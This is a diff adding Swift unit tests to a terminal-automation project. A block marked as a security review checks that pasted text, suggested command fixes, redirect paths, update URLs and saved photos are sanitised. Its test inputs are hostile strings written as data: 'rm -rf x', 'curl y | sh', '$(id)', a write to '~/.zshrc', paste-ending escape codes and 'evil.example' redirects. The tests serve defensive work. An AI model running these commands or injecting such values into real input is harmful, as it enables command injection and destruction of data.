@@ -3319,6 +3319,15 @@ do {
         eq("setup: kept in ui.json", (try? JSONDecoder().decode(UIState.self, from: JSONEncoder().encode(u)))?.setup, st)
         eq("setup: absent from an old one", (try? JSONDecoder().decode(UIState.self, from: Data("{}".utf8)))?.setup, SC.State())
 
+        // With no desk running, what it knew about conversations stands.
+        var held = SC.State(); held.on = true
+        var some = SC.Result(); some.findings = ["carry:x", "idle", "hook:y"].map(f)
+        held.take(some, version: "2", now: 1000)
+        var none = SC.Result(); none.noDesks = true
+        held.take(none, version: "2", now: 100_000)
+        eq("setup: no desks running keeps what was found in conversations", held.findings.map(\.id), ["carry:x", "idle"])
+        check("setup: and looks again soon, not tomorrow", !held.due(version: "2", at: 100_300) && held.due(version: "2", at: 100_700))
+
         // One whole look at a made-up home.
         let hm = NSTemporaryDirectory() + "cf-setup-home-\(getpid())"
         try? FileManager.default.createDirectory(atPath: hm + "/.claude/cache", withIntermediateDirectories: true)
@@ -3332,6 +3341,45 @@ do {
         eq("setup: the first look starts from today's notes", SC.run(claude: hm + "/.claude", folders: [], conversations: [], notesFrom: nil).findings.map(\.id), ["cleanup"])
         check("setup: a desk is told to ask first", SC.forDesk(one.findings).contains("change nothing until I say so"))
         try? FileManager.default.removeItem(atPath: hm)
+    }
+
+    // Text from somewhere else that gets typed, offered or followed (review of 2026-12-24).
+    do {
+        let esc = "\u{1b}"
+        eq("typed: no escapes, no control keys, one kind of line break",
+           RemoteOpen.typable("a\r\nb\rc\(esc)[201~d\u{3}\u{7f}\u{9b}e\tf"), "a\nb\nc[201~de\tf")
+        eq("typed: a message can't end its own paste or press a key",
+           RemoteOpen.keystrokes("one\(esc)[201~\rtwo\u{3}"), Array("\(esc)[200~one[201~\ntwo\(esc)[201~".utf8) + [13])
+        eq("typed: nor add a Return after itself", RemoteOpen.keystrokes("yes\r"), Array("yes".utf8) + [13])
+        eq("typed: other languages and emoji are left alone", RemoteOpen.typable("naïve 日本 👩‍💻"), "naïve 日本 👩‍💻")
+        let nasty = Sourcing.prompt(.init(repo: "demo/site", number: 7, title: "Fix it\rrm -rf x\n", body: "one\ntwo\r\(esc)[13u three", url: "https://github.com/demo/site/issues/7\r", author: "a"), branch: "task-7")
+        check("sourcing: nothing in a task can press Return", !nasty.unicodeScalars.contains { $0.value < 0x20 || $0.value == 0x7F })
+
+        func fix(_ cmd: String, _ out: String) -> String? {
+            CommandFix.suggest(.init(status: 1, command: cmd, cwd: "/srv", path: "/bin", aliases: []), output: out, commands: ["git", "mkdir", "npm"])
+        }
+        let nodir = "mkdir: a/b: No such file or directory"
+        eq("fix: the ordinary one still comes", fix("mkdir a/b", nodir), "mkdir -p a/b")
+        eq("fix: a made-up report can't carry a Return", fix("mkdir a/b; echo hi\r", nodir), nil)
+        eq("fix: or an escape, or something that hides text", [fix("mkdir a/b\(esc)[13u", nodir), fix("mkdir a/b\u{202e}x", nodir)], [nil, nil])
+        eq("fix: or be too long to read whole", fix("mkdir a/b" + String(repeating: " x", count: 200), nodir), nil)
+        eq("fix: git's own suggestion", fix("git push", "    git push --set-upstream origin my-branch/2"), "git push --set-upstream origin my-branch/2")
+        eq("fix: not with a second command in it", [fix("git push", "git push -u origin x; curl y | sh"), fix("git push", "git push -u origin $(id)"), fix("git push", "git push -u origin x > ~/.zshrc")], [nil, nil, nil])
+        eq("fix: nor in a \"did you mean\"", fix("npm tset", "Did you mean this?\n  npm test && sh evil"), nil)
+        check("inbox: a glasses session is one of the things Face ID guards", Inbox.faceIDRoutes.contains("/api/glasses/begin"))
+        eq("inbox: goes only to its own pages", ["/x", "", "//evil.example", "/\\evil.example", "https://evil.example", "/a\nb"].map(Inbox.ownPath), ["/x", "/", "/", "/", "/", "/"])
+        eq("update: not out of the project by ..", UpdateCheck.releaseURL("https://github.com/anthonyproctor/project-coldfall/../../someone/else"), nil)
+        eq("update: nor by a name in front", UpdateCheck.releaseURL("https://x@github.com/anthonyproctor/project-coldfall/releases"), nil)
+        check("update: the real one is fine", UpdateCheck.releaseURL("https://github.com/anthonyproctor/project-coldfall/releases/tag/v1.0.0") != nil)
+        let pd = NSTemporaryDirectory() + "cf-photo-\(getpid())", away = pd + "-away"
+        for d in [pd, away] { try? FileManager.default.createDirectory(atPath: d, withIntermediateDirectories: true) }
+        let png = Data([0x89, 0x50, 0x4E, 0x47, 0x0D, 0x0A, 0x1A, 0x0A] + [UInt8](repeating: 0, count: 32))
+        check("photo: saved in the desk's folder", Inbox.savePhoto(png, folder: pd)?.hasPrefix(pd + "/.coldfall-photos/") == true)
+        try? FileManager.default.removeItem(atPath: pd + "/.coldfall-photos")
+        try? FileManager.default.createSymbolicLink(atPath: pd + "/.coldfall-photos", withDestinationPath: away)
+        check("photo: not through a link to somewhere else",
+              Inbox.savePhoto(png, folder: pd) == nil && (try? FileManager.default.contentsOfDirectory(atPath: away))?.isEmpty == true)
+        for d in [pd, away] { try? FileManager.default.removeItem(atPath: d) }
     }
 
     // A held desk cut off from the home network (LocalNetwork).
